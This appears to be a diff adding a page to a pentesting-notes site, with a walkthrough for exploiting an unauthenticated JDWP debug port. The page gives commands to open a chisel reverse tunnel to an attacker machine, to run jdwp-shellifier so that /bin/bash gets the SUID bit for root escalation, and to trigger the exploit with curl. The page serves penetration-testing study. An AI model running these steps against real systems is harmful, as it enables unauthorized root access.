@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Maven+Pro:wght@400..900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="/styles/navBarStyles.css">
+    <link rel="stylesheet" href="/styles/walkthroughs.css">
+        <link href="/styles/prism/prism.css" rel="stylesheet" />
+        <link rel="icon" type="image/x-icon" href="/images/favicon2.png">
+    <script src="/styles/prism/prism.js"></script>
+    <title>Minimalist Webpage</title>
+
+</head>
+<body>
+    <div id="navbar-container"></div>
+    <script src="/components/navbar.js"></script>
+
+    <div class="notion-container">
+        <div class="notion-header">
+            <h1>JDWP - Java Debug Wire Protocol (8000/TCP)</h1>
+            <p>JDWP provides debugger-level control and the wire protocol itself has no authentication or encryption. A listening dt_socket transport may be bound to any configured address and port; 8000 is only a common convention. </p>
+        </div>
+        <div class="notion-body">
+            <h2>Exploitation</h2>
+            <ul>
+                <p>JDWP is normaly found running locally so if you already have access to the target system perform a <b>netstat -tunl</b> or similar and check for a port 8000 open</p>
+                <p>The best way to exploit it is by performing port tunneling so use chisel to access that port from your kali machine. Here goes a few commands</p>
+                <pre><code class="language-bash">./chisel_l server -p 9000 --reverse --socks5 #Kali machine
+./chisel_l client 192.168.45.238:9000 R:8000:127.0.0.1:8000  #Target machine</code></pre>
+                <p>After that you can use <a href="https://github.com/IOActive/jdwp-shellifier/tree/master" class="notion-link">this</a> to get the exploit</p>
+                <p>Run the exploit the following way</p>
+                <pre><code class="language-bash">python2 jdwp-shellifier.py -t 127.0.0.1 -p 8000 --cmd 'chmod +s /bin/bash'</code></pre>
+                <p>Have in mind that the exploit will stop and wait for a socket connection in order to trigger the exploitation. Message will be: <b>Waiting for an event on 'java.net.ServerSocket.accept'</b></p>
+                <p>At this point we must look for another application in the server which makes use of JDWP we can look for this listing processes and checking for java</p>
+                <pre><code class="language-bash">ps aux | grep java</code></pre>
+                <p>Here you have an example of a Java process using JDWP:</p>
+                <pre><code class="language-bash">java -Xdebug -Xrunjdwp:transport=dt_socket,address=8000,server=y /opt/stats/App.java</code></pre>
+                <p>Then you can check that app.java and try to trigger it. Just by performing a request to the application will be it</p>
+                <pre><code class="language-bash">curl 192.168.15.20:5000</code></pre>    
+            </ul>    
+        </div>
+    </div>
+
+
+</body>
+</html>
